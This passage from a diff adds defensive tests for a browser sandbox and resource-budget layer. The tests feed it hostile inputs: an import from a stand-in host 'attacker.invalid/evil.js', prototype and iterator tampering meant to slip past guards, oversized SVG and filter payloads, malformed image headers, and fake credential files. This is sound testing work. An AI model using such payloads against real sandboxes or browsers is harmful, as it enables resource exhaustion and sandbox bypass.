+  // 4. Canvas2D filter radius/chain/url/escape & shadowBlur bounds + CSSStyleSheet.replace instance .then & @import + CSS.registerProperty disabled in reused frames.
+  {
+    const res = spawnSync(
+      process.execPath,
+      [
+        "--input-type=module",
+        "-e",
+        `
+        import assert from "node:assert/strict";
+        import { installGraphicsAllocationGuards } from "./shared/graphics-budget.ts";
+
+        class FakeCtx2D {
+          constructor() { this._filter = "none"; this._shadowBlur = 0; }
+          get filter() { return this._filter; }
+          set filter(v) { this._filter = v; }
+          get shadowBlur() { return this._shadowBlur; }
+          set shadowBlur(v) { this._shadowBlur = v; }
+        }
+        let nativeReplaceCalled = 0;
+        class FakeCSSStyleSheet {
+          replace(text) {
+            nativeReplaceCalled++;
+            return Promise.resolve(this);
+          }
+          replaceSync() {}
+          insertRule() {}
+          addRule() {}
+        }
+        let regPropCalled = 0;
+        globalThis.CanvasRenderingContext2D = FakeCtx2D;
+        globalThis.CSSStyleSheet = FakeCSSStyleSheet;
+        globalThis.CSS = { registerProperty() { regPropCalled++; } };
+
+        let epoch = 1;
+        installGraphicsAllocationGuards({
+          maxSurfaceDim: 4096,
+          asyncEpoch: { getEpoch: () => epoch, isActive: () => true },
+        });
+
+        const ctx = new FakeCtx2D();
+        ctx.filter = "blur(4px) drop-shadow(2px 4px 8px rgba(0, 0, 0, 0.5)) brightness(1.2)";
+        assert.ok(ctx.filter.includes("blur(4px)"));
+        ctx.shadowBlur = 16;
+        assert.equal(ctx.shadowBlur, 16);
+
+        assert.throws(() => { ctx.filter = "blur(1000px)"; }, /blur\\(\\) radius/i);
+        assert.throws(() => { ctx.filter = "blur(10em)"; }, /blur\\(\\) radius/i);
+        assert.throws(() => { ctx.filter = "drop-shadow(0 0 500px red)"; }, /blur radius/i);
+        assert.throws(() => { ctx.filter = "blur(20px) ".repeat(8); }, /cumulative blur/i);
+        assert.throws(() => { ctx.filter = "brightness(1) ".repeat(9); }, /maximum function chain/i);
+        assert.throws(() => { ctx.filter = "url(#f)"; }, /not allowed/i);
+        assert.throws(() => { ctx.filter = "blur(10\\\\70 x)"; }, /backslash/i);
+        assert.throws(() => { ctx.shadowBlur = 500; }, /shadowBlur/i);
+
+        // CSS.registerProperty disabled in reused frames.
+        assert.throws(() => { globalThis.CSS.registerProperty({ name: "--x", syntax: "*", inherits: false }); }, /disabled/i);
+        assert.equal(regPropCalled, 0);
+
+        // CSSStyleSheet.replace blocks @import and neutralizes instance .then getter before resolving.
+        const sheet1 = new FakeCSSStyleSheet();
+        let thenFired = false;
+        Object.defineProperty(sheet1, "then", {
+          configurable: true,
+          get() { thenFired = true; return undefined; },
+        });
+        await sheet1.replace("body { color: red; }");
+        assert.equal(thenFired, false, "CSSStyleSheet instance .then getter must never fire during replace()");
+        assert.equal(Object.getOwnPropertyDescriptor(sheet1, "then")?.configurable, false);
+
+        const sheet2 = new FakeCSSStyleSheet();
+        await assert.rejects(() => sheet2.replace('@import url("/index.html");'), /@import/i);
+        const sheet3 = new FakeCSSStyleSheet();
+        Object.defineProperty(sheet3, "then", { configurable: false, get() { thenFired = true; return undefined; } });
+        await assert.rejects(() => sheet3.replace("a{}"), /non-configurable own 'then'/i);
+        assert.equal(thenFired, false);
+        console.log("OK");
+        `,
+      ],
+      { encoding: "utf8", timeout: 10000 },
+    );
+    assert.equal(res.status, 0, `Canvas2D/CSSStyleSheet/CSS.registerProperty test failed: ${res.stderr}`);
+    assert.equal(res.stdout.trim(), "OK");
+  }
+
+  // 5. Audio budget: createFeedbackDelay().start() enforces AudioParam timeline cap, PannerNode HRTF & distinct sampleRate caps, and WindowProperties/document EventTarget lockdown.
+  {
+    const res = spawnSync(
+      process.execPath,
+      [
+        "--input-type=module",
+        "-e",
+        `
+        import assert from "node:assert/strict";
+        import { installAudioAllocationGuards, lockWebAudioPrototypes, HRTF_PANNER_NODE_SAMPLES, HRTF_DATABASE_SAMPLES } from "./shared/audio-budget.ts";
+
+        let nativeSetValCalls = 0;
+        class FakeEventTarget {
+          addEventListener() {}
+          removeEventListener() {}
+          dispatchEvent() { return true; }
+          when() { return {}; }
+        }
+        class FakeAudioParam {
+          constructor() { this._v = 0; }
+          get value() { return this._v; }
+          set value(v) { this._v = v; }
+          setValueAtTime(v, t) { nativeSetValCalls++; return this; }
+          linearRampToValueAtTime() { return this; }
+          exponentialRampToValueAtTime() { return this; }
+          setTargetAtTime() { return this; }
+          setValueCurveAtTime() { return this; }
+          cancelScheduledValues() { return this; }
+          cancelAndHoldAtTime() { return this; }
+        }
+        class FakeAudioNode extends FakeEventTarget {
+          constructor(ctx) { super(); this._ctx = ctx; }
+          get context() { return this._ctx; }
+          connect(d) { return d; }
+          disconnect() {}
+        }
+        class FakeDelayNode extends FakeAudioNode {
+          constructor(ctx) { super(ctx); this.delayTime = new FakeAudioParam(); }
+        }
+        class FakeGainNode extends FakeAudioNode {
+          constructor(ctx) { super(ctx); this.gain = new FakeAudioParam(); }
+        }
+        class FakePannerNode extends FakeAudioNode {
+          constructor(ctx, opts = {}) {
+            super(ctx);
+            this._pm = opts.panningModel ?? "equalpower";
+          }
+          get panningModel() { return this._pm; }
+          set panningModel(v) { this._pm = v; }
+        }
+        class FakeBaseAudioContext extends FakeEventTarget {
+          constructor(sr = 48000) { super(); this._sr = sr; }
+          get sampleRate() { return this._sr; }
+          createDelay() { return new FakeDelayNode(this); }
+          createGain() { return new FakeGainNode(this); }
+          createFeedbackDelay() { return new FakeDelayNode(this); }
+          createPanner() { return new FakePannerNode(this); }
+        }
+        globalThis.EventTarget = FakeEventTarget;
+        globalThis.AudioParam = FakeAudioParam;
+        globalThis.AudioNode = FakeAudioNode;
+        globalThis.DelayNode = FakeDelayNode;
+        globalThis.GainNode = FakeGainNode;
+        globalThis.PannerNode = FakePannerNode;
+        globalThis.BaseAudioContext = FakeBaseAudioContext;
+
+        const budget = installAudioAllocationGuards({ maxParamTimelineEvents: 5, maxHrtfSampleRates: 2 });
+        const ctx1 = new FakeBaseAudioContext(44100);
+        const fd = ctx1.createFeedbackDelay(0.5, 0.25, 0.4);
+        for (let i = 0; i < 5; i++) fd.start(i);
+        assert.throws(() => fd.start(5), /maximum scheduled timeline events/i);
+        assert.equal(nativeSetValCalls, 5, "createFeedbackDelay.start() must invoke guarded AudioParam.setValueAtTime");
+
+        // PannerNode HRTF constructor & panningModel setter budget + distinct sampleRate cap.
+        const beforeHrtf = budget.liveSamples();
+        const p1 = new PannerNode(ctx1, { panningModel: "HRTF" });
+        assert.equal(budget.liveSamples() - beforeHrtf, HRTF_DATABASE_SAMPLES + HRTF_PANNER_NODE_SAMPLES);
+        p1.panningModel = "equalpower";
+        assert.equal(budget.liveSamples() - beforeHrtf, HRTF_DATABASE_SAMPLES);
+        const p2 = ctx1.createPanner();
+        p2.panningModel = "HRTF";
+        assert.equal(budget.liveSamples() - beforeHrtf, HRTF_DATABASE_SAMPLES + HRTF_PANNER_NODE_SAMPLES);
+        const ctx2 = new FakeBaseAudioContext(48000);
+        const p3 = new PannerNode(ctx2, { panningModel: "HRTF" });
+        assert.equal(p3.panningModel, "HRTF");
+        const ctx3 = new FakeBaseAudioContext(44101);
+        assert.throws(() => new PannerNode(ctx3, { panningModel: "HRTF" }), /HRTF distinct sample rate limit/i);
+
+        // lockWebAudioPrototypes must reject WindowProperties (no own constructor) & document assignment.
+        const fakeWindowProperties = Object.create(FakeEventTarget.prototype);
+        const fakeWinProto = Object.create(fakeWindowProperties);
+        const fakeDoc = Object.create(FakeEventTarget.prototype);
+        const fakeWinTarget = Object.create(fakeWinProto);
+        Object.assign(fakeWinTarget, {
+          EventTarget: FakeEventTarget,
+          AudioNode: FakeAudioNode,
+          BaseAudioContext: FakeBaseAudioContext,
+          document: fakeDoc,
+        });
+        lockWebAudioPrototypes({ target: fakeWinTarget });
+        assert.throws(() => { fakeWindowProperties.addEventListener = () => {}; }, TypeError);
+        assert.throws(() => { fakeWindowProperties.removeEventListener = () => {}; }, TypeError);
+        assert.throws(() => { fakeWindowProperties.when = () => {}; }, TypeError);
+        assert.throws(() => { fakeDoc.addEventListener = () => {}; }, TypeError);
+        assert.throws(() => { fakeWinTarget.addEventListener = () => {}; }, TypeError);
+        console.log("OK");
+        `,
+      ],
+      { encoding: "utf8", timeout: 10000 },
+    );
+    assert.equal(res.status, 0, `AudioBudget/PannerNode/WindowProperties test failed: ${res.stderr}`);
+    assert.equal(res.stdout.trim(), "OK");
+  }
+
+  // 6. Frame sandbox: SecureContext browser-IPC Promise APIs blocked, host singletons sealed, and performance/window.name/CSS.highlights cleared on resetEpoch.
+  {
+    const res = spawnSync(
+      process.execPath,
+      [
+        "--input-type=module",
+        "-e",
+        `
+        import assert from "node:assert/strict";
+        import { installUntrustedFrameSandbox, installScopedEventListeners, DEFAULT_BLOCKED_GLOBALS, BLOCKED_NAVIGATOR_GETTERS } from "./shared/frame-sandbox.ts";
+        import { lockSandboxBuiltins } from "./shared/strudel-sandbox.ts";
+
+        for (const g of ["launchQueue", "LaunchQueue", "crashReport", "CrashReportContext", "Profiler", "Highlight", "HighlightRegistry"]) {
+          assert.ok(DEFAULT_BLOCKED_GLOBALS.includes(g), "DEFAULT_BLOCKED_GLOBALS must include " + g);
+        }
+        for (const p of ["login", "protectedAudience", "createAuctionNonce", "clearOriginJoinedAdInterestGroups", "joinAdInterestGroup", "leaveAdInterestGroup", "runAdAuction", "registerProtocolHandler"]) {
+          assert.ok(BLOCKED_NAVIGATOR_GETTERS.includes(p), "BLOCKED_NAVIGATOR_GETTERS must include " + p);
+        }
+
+        let marksCleared = 0, measuresCleared = 0, resCleared = 0, hlCleared = 0;
+        class FakePerf {
+          clearMarks() { marksCleared++; }
+          clearMeasures() { measuresCleared++; }
+          clearResourceTimings() { resCleared++; }
+        }
+        class FakeHighlights {
+          clear() { hlCleared++; }
+        }
+        const fakeDoc = {
+          documentElement: {},
+          head: {},
+          body: {},
+          fonts: {},
+        };
+        const fakeNav = { connection: {} };
+        const fakeScreen = { orientation: {} };
+        const fakeHistory = {};
+        const fakeVV = {};
+        const fakeCSS = { highlights: new FakeHighlights() };
+        const fakeWin = {
+          name: "epoch1-secret",
+          performance: new FakePerf(),
+          Performance: FakePerf,
+          document: fakeDoc,
+          navigator: fakeNav,
+          screen: fakeScreen,
+          history: fakeHistory,
+          visualViewport: fakeVV,
+          CSS: fakeCSS,
+        };
+        const scoped = installScopedEventListeners({ target: fakeWin, label: "Pass60Reset" });
+        scoped.resetEpoch();
+        assert.equal(marksCleared, 1, "resetEpoch must call performance.clearMarks()");
+        assert.equal(measuresCleared, 1, "resetEpoch must call performance.clearMeasures()");
+        assert.equal(resCleared, 1, "resetEpoch must call performance.clearResourceTimings()");
+        assert.equal(hlCleared, 1, "resetEpoch must clear CSS.highlights if present");
+        assert.equal(fakeWin.name, "", "resetEpoch must reset window.name");
+
+        // Shadowing own window.name over a prototype/own native accessor must also be cleared on resetEpoch.
+        let nativeBackingName = "initial";
+        class FakeWinWithProtoName {}
+        Object.defineProperty(FakeWinWithProtoName.prototype, "name", {
+          configurable: true,
+          enumerable: true,
+          get() { return nativeBackingName; },
+          set(v) { nativeBackingName = String(v); },
+        });
+        const protoWin = new FakeWinWithProtoName();
+        protoWin.Window = FakeWinWithProtoName;
+        const protoScoped = installScopedEventListeners({ target: protoWin, label: "Pass60ProtoName" });
+        Object.defineProperty(protoWin, "name", { value: "shadowed-secret", writable: true, configurable: true, enumerable: true });
+        protoScoped.resetEpoch();
+        assert.equal(protoWin.name, "", "resetEpoch must clear shadowed own window.name");
+        assert.equal(nativeBackingName, "", "resetEpoch must also invoke native window.name setter");
+
+        lockSandboxBuiltins({ target: fakeWin, includeIterators: false });
+        for (const [label, obj] of [
+          ["document", fakeDoc],
+          ["documentElement", fakeDoc.documentElement],
+          ["head", fakeDoc.head],
+          ["body", fakeDoc.body],
+          ["navigator", fakeNav],
+          ["navigator.connection", fakeNav.connection],
+          ["screen", fakeScreen],
+          ["screen.orientation", fakeScreen.orientation],
+          ["history", fakeHistory],
+          ["visualViewport", fakeVV],
+          ["CSS", fakeCSS],
+        ]) {
+          assert.equal(Object.isExtensible(obj), false, label + " must be non-extensible after lockSandboxBuiltins");
+        }
+        console.log("OK");
+        `,
+      ],
+      { encoding: "utf8", timeout: 10000 },
+    );
+    assert.equal(res.status, 0, `Frame sandbox / host singleton seal test failed: ${res.stderr}`);
+    assert.equal(res.stdout.trim(), "OK");
+  }
+
+  // 7. bevy-slice/scripts/notices.py safe_notice_file must reject excluded ancestor segments (.git/config, .env/secret.txt).
+  {
+    const noticesScript = join(process.cwd(), "bevy-slice", "scripts", "notices.py");
+    const tmpDir = mkdtempSync(join(tmpdir(), "omnisynth-notices-p60-"));
+    try {
+      const crateDir = join(tmpDir, "crate");
+      mkdirSync(join(crateDir, ".git"), { recursive: true });
+      mkdirSync(join(crateDir, ".env"), { recursive: true });
+      mkdirSync(join(crateDir, ".tmp"), { recursive: true });
+      writeFileSync(join(crateDir, "LICENSE"), "MIT OK");
+      writeFileSync(join(crateDir, ".git", "config"), "[remote]\nurl=https://user:pass@example.com");
+      writeFileSync(join(crateDir, ".env", "secret.txt"), "TOKEN=1");
+      writeFileSync(join(crateDir, ".tmp", "leak.txt"), "TMP=1");
+      symlinkSync(join(crateDir, ".git", "config"), join(crateDir, "NOTICE_GIT"));
+      symlinkSync(join(crateDir, ".env", "secret.txt"), join(crateDir, "LICENSE_ENV"));
+      const pyCheck = spawnSync(
+        "python3",
+        [
+          "-c",
+          `
+import ast, pathlib
+src = pathlib.Path(${JSON.stringify(noticesScript)}).read_text()
+tree = ast.parse(src)
+ns = {"Path": pathlib.Path}
+for node in tree.body:
+    if isinstance(node, (ast.Assign, ast.FunctionDef)):
+        if isinstance(node, ast.Assign) and any(isinstance(t, ast.Name) and t.id in ("SENSITIVE_EXTS", "SENSITIVE_NAMES") for t in node.targets):
+            exec(compile(ast.Module(body=[node], type_ignores=[]), "<notices>", "exec"), ns)
+        elif isinstance(node, ast.FunctionDef) and node.name == "safe_notice_file":
+            exec(compile(ast.Module(body=[node], type_ignores=[]), "<notices>", "exec"), ns)
+fn = ns["safe_notice_file"]
+root = pathlib.Path(${JSON.stringify(crateDir)}).resolve(strict=True)
+assert fn(root / "LICENSE", root) == (root / "LICENSE")
+assert fn(root / ".git" / "config", root) is None
+assert fn(root / ".env" / "secret.txt", root) is None
+assert fn(root / ".tmp" / "leak.txt", root) is None
+assert fn(root / "NOTICE_GIT", root) is None
+assert fn(root / "LICENSE_ENV", root) is None
+print("OK")
+`,
+        ],
+        { encoding: "utf8", timeout: 5000 },
+      );
+      assert.equal(pyCheck.status, 0, `notices.py ancestor-segment check failed: ${pyCheck.stderr}`);
+      assert.equal(pyCheck.stdout.trim(), "OK");
+    } finally {
+      rmSync(tmpDir, { recursive: true, force: true });
+    }
+  }
+});
+
+test("Pass 61: Array.prototype/iterator bypasses, WebGL1 bufferData, Canvas2D drop-shadow math fns, AVIF irot & duplicate EXIF 0x0112, SVG offset-path/baseline-shift, FontFace resurrection, PannerNode invalid-enum, singleton seals, Blob URL bounds, bridge TOCTOU/oracle, and --json C1 escaping", async () => {
+  // 1. Array.prototype numeric index accessors & Symbol.iterator tampering must NOT bypass worklet, CSS, SVG, or AVIF guards.
+  {
+    const res = spawnSync(
+      process.execPath,
+      [
+        "--input-type=module",
+        "-e",
+        `
+        import assert from "node:assert/strict";
+        import { createWorkletModuleAnalyzer } from "./shared/worklet-guard.ts";
+        import { extractCssDataUrls, inspectSvgPayload } from "./shared/graphics-budget.ts";
+
+        const analyze = createWorkletModuleAnalyzer();
+        for (let i = 0; i < 8; i++) {
+          Object.defineProperty(Array.prototype, i, {
+            configurable: true,
+            set() {},
+            get() { return { kind: "other", value: "0", depth: 0, start: 0, end: 1 }; },
+          });
+        }
+        Array.prototype[Symbol.iterator] = function* () {};
+
+        const staticRes = analyze('import "https://attacker.invalid/evil.js";');
+        assert.equal(staticRes.specifiers.length, 1);
+        assert.equal(staticRes.specifiers[0].value, "https://attacker.invalid/evil.js");
+        assert.throws(() => analyze('import("https://attacker.invalid/evil.js");'), /dynamic import/i);
+
+        const cssUrls = extractCssDataUrls('background: url("data:image/svg+xml,<svg width=99999 height=99999/>")');
+        assert.equal(cssUrls.length, 1);
+
+        const enc = (s) => new TextEncoder().encode(s);
+        const svgBadFilter = inspectSvgPayload(enc('<svg width="99999" height="99999"><filter id="f"><feGaussianBlur stdDeviation="9999"/></filter></svg>'));
+        assert.equal(svgBadFilter.ok, false);
+        const svgBadScale = inspectSvgPayload(enc('<svg width="100" height="100"><g transform="scale(9999)"><filter id="f" width="99999"><feGaussianBlur stdDeviation="10"/></filter></g></svg>'));
+        assert.equal(svgBadScale.ok, false);
+        console.log("OK");
+        `,
+      ],
+      { encoding: "utf8", timeout: 10000 },
+    );
+    assert.equal(res.status, 0, `Array.prototype/iterator guard test failed: ${res.stderr}`);
+    assert.equal(res.stdout.trim(), "OK");
+  }
+
+  // 2. WebGL %MapIteratorPrototype%/%SetIteratorPrototype% tampering, WebGL 1.0 & WebGL2 ArrayBuffer 5-arg bufferData bypass, and Canvas2D drop-shadow math functions.
+  {
+    const res = spawnSync(
+      process.execPath,
+      [
+        "--input-type=module",
+        "-e",
+        `
+        import assert from "node:assert/strict";
+        import { installGraphicsAllocationGuards, MAX_WEBGL_BUFFER_BYTES } from "./shared/graphics-budget.ts";
+
+        const origMapIter = Object.getPrototypeOf(new Map().values());
+        const origSetIter = Object.getPrototypeOf(new Set().values());
+        let lastGl1BufArgs = null;
+        let lastGl2BufArgs = null;
+        class FakeWebGL {
+          constructor() { this.tex = null; this.buf = null; this.fbo = null; this.fboAtt = new Map(); }
+          createTexture() { return { kind: "tex" }; }
+          createBuffer() { return { kind: "buf" }; }
+          createFramebuffer() { return { kind: "fbo" }; }
+          bindTexture(_t, tex) { this.tex = tex; }
+          bindBuffer(_t, buf) { this.buf = buf; }
+          bindFramebuffer(_t, fbo) { this.fbo = fbo; }
+          getParameter(p) {
+            if (p === 0x8069) return this.tex;
+            if (p === 0x8894) return this.buf;
+            if (p === 0x8ca6) return this.fbo;
+            return null;
+          }
+          getBufferParameter() { return 0; }
+          texImage2D() {}
+          framebufferTexture2D(_t, att, _tt, tex) {
+            if (this.fbo) this.fboAtt.set(att, tex);
+          }
+          getFramebufferAttachmentParameter(_t, att, pname) {
+            const obj = this.fbo ? this.fboAtt.get(att) ?? null : null;
+            if (pname === 0x8cd0) return obj ? 0x1702 : 0; // OBJECT_TYPE -> TEXTURE / NONE
+            if (pname === 0x8cd1) return obj; // OBJECT_NAME
+            return null;
+          }
+          deleteTexture() {}
+          deleteFramebuffer() {}
+          bufferData(...args) { lastGl1BufArgs = args; }
+        }
+        class FakeWebGL2 extends FakeWebGL {
+          getParameter(p) { return super.getParameter(p); }
+          bufferData(...args) { lastGl2BufArgs = args; }
+        }
+        class FakeCtx2D {
+          constructor() { this._f = "none"; }
+          get filter() { return this._f; }
+          set filter(v) { this._f = v; }
+        }
+        globalThis.WebGLRenderingContext = FakeWebGL;
+        globalThis.WebGL2RenderingContext = FakeWebGL2;
+        globalThis.CanvasRenderingContext2D = FakeCtx2D;
+
+        const { webgl } = installGraphicsAllocationGuards({ maxDim: 4096, maxLiveWebglBytes: 256 * 1024 * 1024 });
+
+        // Tamper Map/Set iterator prototypes AFTER guard install.
+        origMapIter[Symbol.iterator] = function* () {};
+        origSetIter[Symbol.iterator] = function* () {};
+
+        const gl1 = new FakeWebGL();
+        const tex = gl1.createTexture();
+        gl1.bindTexture(0x0de1, tex);
+        gl1.texImage2D(0x0de1, 0, 0x1908, 4096, 4096, 0, 0x1908, 0x1401, null);
+        const beforeMip = webgl.liveBytes();
+        assert.ok(beforeMip >= 64 * 1024 * 1024);
+        // Uploading a 1x1 level-1 mip must NOT shrink level-0 VRAM to 4 bytes.
+        gl1.texImage2D(0x0de1, 1, 0x1908, 1, 1, 0, 0x1908, 0x1401, null);
+        assert.ok(webgl.liveBytes() >= 64 * 1024 * 1024, "level-1 mip must not zero level-0 VRAM");
+
+        // Attaching texture to FBO and deleting texture must retain VRAM despite SetIterator tampering.
+        const fbo = gl1.createFramebuffer();
+        gl1.bindFramebuffer(0x8d40, fbo);
+        gl1.framebufferTexture2D(0x8d40, 0x8ce0, 0x0de1, tex, 0);
+        gl1.bindFramebuffer(0x8d40, null);
+        gl1.deleteTexture(tex);
+        assert.ok(webgl.liveBytes() >= 64 * 1024 * 1024, "FBO-retained texture VRAM must stay billed");
+        gl1.deleteFramebuffer(fbo);
+        assert.equal(webgl.liveBytes(), 0, "deleting FBO releases retained texture VRAM");
+
+        // WebGL 1.0 bufferData must ignore 5-arg length and enforce full view byteLength.
+        const b1 = gl1.createBuffer();
+        gl1.bindBuffer(0x8892, b1);
+        const oversizedView = new Uint8Array(MAX_WEBGL_BUFFER_BYTES + 1024);
+        assert.throws(() => gl1.bufferData(0x8892, oversizedView, 0x88e4, 0, 1), /exceeds maximum/i);
+        const smallView = new Uint8Array(4096);
+        gl1.bufferData(0x8892, smallView, 0x88e4, 0, 1);
+        assert.equal(lastGl1BufArgs.length, 3, "WebGL 1.0 must forward only 3 args");
+        assert.equal(webgl.liveBytes(), 4096, "WebGL 1.0 must bill full view byteLength");
+
+        // WebGL 2.0 bufferData with raw ArrayBuffer must NOT honor 5-arg length (WebGL2 §3.7.4).
+        const gl2 = new FakeWebGL2();
+        const b2 = gl2.createBuffer();
+        gl2.bindBuffer(0x8892, b2);
+        const oversizedAb = new ArrayBuffer(MAX_WEBGL_BUFFER_BYTES + 1024);
+        assert.throws(() => gl2.bufferData(0x8892, oversizedAb, 0x88e4, 0, 1), /exceeds maximum/i);
+        // WebGL 2.0 with TypedArray view still supports bounded slice.
+        gl2.bufferData(0x8892, oversizedView, 0x88e4, 0, 1024);
+        assert.equal(lastGl2BufArgs.length, 5);
+        assert.equal(webgl.liveBytes(), 4096 + 1024);
+
+        // Canvas2D drop-shadow rejects CSS Values 4 math functions and arbitrary non-color nested functions.
+        const ctx = new FakeCtx2D();
+        ctx.filter = "drop-shadow(2px 4px 8px rgba(0, 0, 0, 0.5))";
+        assert.throws(() => { ctx.filter = "drop-shadow(0px 0px abs(50000px))"; }, /dynamic CSS functions|not allowed/i);
+        assert.throws(() => { ctx.filter = "drop-shadow(0px 0px hypot(50000px, 50000px))"; }, /dynamic CSS functions|not allowed/i);
+        assert.throws(() => { ctx.filter = "drop-shadow(0px 0px customfn(50000px))"; }, /not allowed/i);
+        console.log("OK");
+        `,
+      ],
+      { encoding: "utf8", timeout: 10000 },
+    );
+    assert.equal(res.status, 0, `WebGL/Canvas2D Pass 61 test failed: ${res.stderr}`);
+    assert.equal(res.stdout.trim(), "OK");
+  }
+
+  // 3. AVIF unassociated irot, duplicate EXIF 0x0112 / count>1, and SVG offset-path/baseline-shift.
+  {
+    const { inspectEncodedImageDimensions, inspectSvgPayload } = await import("../../shared/graphics-budget.ts");
+    const box = (type: string, body: Uint8Array): Uint8Array => {
+      const out = new Uint8Array(8 + body.length);
+      const dv = new DataView(out.buffer);
+      dv.setUint32(0, out.length, false);
+      for (let i = 0; i < 4; i++) out[4 + i] = type.charCodeAt(i);
+      out.set(body, 8);
+      return out;
+    };
+    const concat = (...parts: Uint8Array[]): Uint8Array => {
+      const total = parts.reduce((n, p) => n + p.length, 0);
+      const out = new Uint8Array(total);
+      let off = 0;
+      for (const p of parts) {
+        out.set(p, off);
+        off += p.length;
+      }
+      return out;
+    };
+    // 1x4096 AVIF with irot=1: must set BOTH swappedOrientation and maybeRotated so 1D resize bounds both orientations.
+    const ftyp = box("ftyp", new Uint8Array([0x61, 0x76, 0x69, 0x66, 0, 0, 0, 0, 0x6d, 0x69, 0x66, 0x31]));
+    const ispeBody = new Uint8Array(12);
+    new DataView(ispeBody.buffer).setUint32(4, 1, false);
+    new DataView(ispeBody.buffer).setUint32(8, 4096, false);
+    const ipco = box("ipco", concat(box("ispe", ispeBody), box("irot", new Uint8Array([1]))));
+    const meta = box("meta", concat(new Uint8Array(4), box("iprp", ipco)));
+    const avif = concat(ftyp, meta);
+    const avifRes = inspectEncodedImageDimensions(avif);
+    assert.equal(avifRes.ok, true);
+    if (avifRes.ok) {
+      assert.equal(avifRes.swappedOrientation, true);
+      assert.equal(avifRes.maybeRotated, true, "AVIF irot must set maybeRotated=true to bound unassociated/multi-irot orientation");
+    }
+
+    // 4096x1 JPEG with duplicate EXIF 0x0112 (first=1 normal, second=6 swapped) -> must set maybeRotated=true.
+    const makeExifJpeg = (entries: Array<{ tag: number; type: number; count: number; val: number }>): Uint8Array => {
+      const tiff = new Uint8Array(8 + 2 + entries.length * 12 + 4);
+      const tdv = new DataView(tiff.buffer);
+      tiff[0] = 0x49; tiff[1] = 0x49; // II little-endian
+      tdv.setUint16(2, 42, true);
+      tdv.setUint32(4, 8, true);
+      tdv.setUint16(8, entries.length, true);
+      for (let i = 0; i < entries.length; i++) {
+        const off = 10 + i * 12;
+        tdv.setUint16(off, entries[i].tag, true);
+        tdv.setUint16(off + 2, entries[i].type, true);
+        tdv.setUint32(off + 4, entries[i].count, true);
+        tdv.setUint16(off + 8, entries[i].val, true);
+      }
+      const exifPayload = concat(new Uint8Array([0x45, 0x78, 0x69, 0x66, 0, 0]), tiff);
+      const app1 = new Uint8Array(4 + exifPayload.length);
+      app1[0] = 0xff; app1[1] = 0xe1;
+      new DataView(app1.buffer).setUint16(2, 2 + exifPayload.length, false);
+      app1.set(exifPayload, 4);
+      const sof0 = new Uint8Array([0xff, 0xc0, 0x00, 0x0b, 8, 0x00, 0x01, 0x10, 0x00, 1, 1, 0x11, 0]);
+      return concat(new Uint8Array([0xff, 0xd8]), app1, sof0, new Uint8Array([0xff, 0xd9]));
+    };
+    const dupExif = inspectEncodedImageDimensions(
+      makeExifJpeg([
+        { tag: 0x0112, type: 3, count: 1, val: 1 },
+        { tag: 0x0112, type: 3, count: 1, val: 6 },
+      ]),
+    );
+    assert.equal(dupExif.ok, true);
+    if (dupExif.ok) {
+      assert.equal(dupExif.maybeRotated, true, "duplicate EXIF 0x0112 must set maybeRotated=true");
+    }
+    const countGt1Exif = inspectEncodedImageDimensions(
+      makeExifJpeg([{ tag: 0x0112, type: 3, count: 2, val: 1 }]),
+    );
+    assert.equal(countGt1Exif.ok, true);
+    if (countGt1Exif.ok) {
+      assert.equal(countGt1Exif.maybeRotated, true, "EXIF 0x0112 with count !== 1 must set maybeRotated=true");
+    }
+
+    // SVG offset-path, offset, and baseline-shift blocked on filtered SVGs.
+    const encSvg = (s: string) => new TextEncoder().encode(s);
+    assert.equal(
+      inspectSvgPayload(encSvg(`<svg width="100" height="100"><filter id="f"><feGaussianBlur stdDeviation="4"/></filter><g filter="url(#f)"><rect style="offset-path: path('M 100000 100000')"/></g></svg>`)).ok,
+      false,
+    );
+    assert.equal(
+      inspectSvgPayload(encSvg(`<svg width="100" height="100"><filter id="f"><feGaussianBlur stdDeviation="4"/></filter><g filter="url(#f)"><text><tspan baseline-shift="100000px">X</tspan></text></g></svg>`)).ok,
+      false,
+    );
+    assert.equal(
+      inspectSvgPayload(encSvg(`<svg width="100" height="100"><filter id="f"><feGaussianBlur stdDeviation="4"/></filter><g filter="url(#f)"><text><tspan style="baseline-shift: 100000px">X</tspan></text></g></svg>`)).ok,
+      false,
+    );
+  }
+
+  // 4. FontFace prototype lockdown before global delete, DocumentTimeline seal, PannerNode invalid-enum, singleton seals, and URL.createObjectURL bounds/revocation.
+  {
+    const res = spawnSync(
+      process.execPath,
+      [
+        "--input-type=module",
+        "-e",
+        `
+        import assert from "node:assert/strict";
+        import { installUntrustedFrameSandbox, installReusedFrameAsyncGuards } from "./shared/frame-sandbox.ts";
+        import { installAudioAllocationGuards, HRTF_DATABASE_SAMPLES, HRTF_PANNER_NODE_SAMPLES } from "./shared/audio-budget.ts";
+        import { installGraphicsAllocationGuards, MAX_LIVE_BLOB_URL_BYTES } from "./shared/graphics-budget.ts";
+        import { lockSandboxBuiltins } from "./shared/strudel-sandbox.ts";
+
+        // Let Node 22's lazy undici llhttp WebAssembly initialization settle before
+        // installUntrustedFrameSandbox() deletes globalThis.WebAssembly.
+        if (typeof fetch === "function") {
+          try { await fetch("http://127.0.0.1:1", { signal: AbortSignal.timeout(50) }); } catch {}
+        }
+        await new Promise((r) => setTimeout(r, 50));
+
+        class FakeFontFace {
+          load() { return Promise.resolve(this); }
+          get loaded() { return Promise.resolve(this); }
+        }
+        class FakeFontFaceSet {
+          add() {}
+          load() { return Promise.resolve([]); }
+          get ready() { return Promise.resolve(this); }
+        }
+        class FakeAnimationTimeline {}
+        class FakeDocumentTimeline extends FakeAnimationTimeline {}
+        class FakeCrypto {
+          getRandomValues(a) { return a; }
+          randomUUID() { return "00000000-0000-4000-8000-000000000000"; }
+        }
+        class FakePannerNode {
+          constructor(ctx, opts) {
+            this.context = ctx;
+            this._pm = opts?.panningModel === "HRTF" ? "HRTF" : "equalpower";
+          }
+          get panningModel() { return this._pm; }
+          set panningModel(v) {
+            // Blink WebIDL enum silently ignores invalid enum values.
+            if (v === "equalpower" || v === "HRTF") this._pm = v;
+          }
+        }
+        class FakeAudioContext {
+          constructor() { this.sampleRate = 48000; }
+          createPanner() { return new FakePannerNode(this); }
+        }
+
+        const fontFaceProto = FakeFontFace.prototype;
+        const docTimelineProto = FakeDocumentTimeline.prototype;
+        const fakeFonts = new FakeFontFaceSet();
+        const fakeTimeline = new FakeDocumentTimeline();
+        const fakeBodyStyle = {};
+        const fakeImpl = {};
+        const fakeStyleSheets = {};
+        const fakeCrypto = new FakeCrypto();
+        const revokedUrls = [];
+        let urlSeq = 0;
+
+        globalThis.FontFace = FakeFontFace;
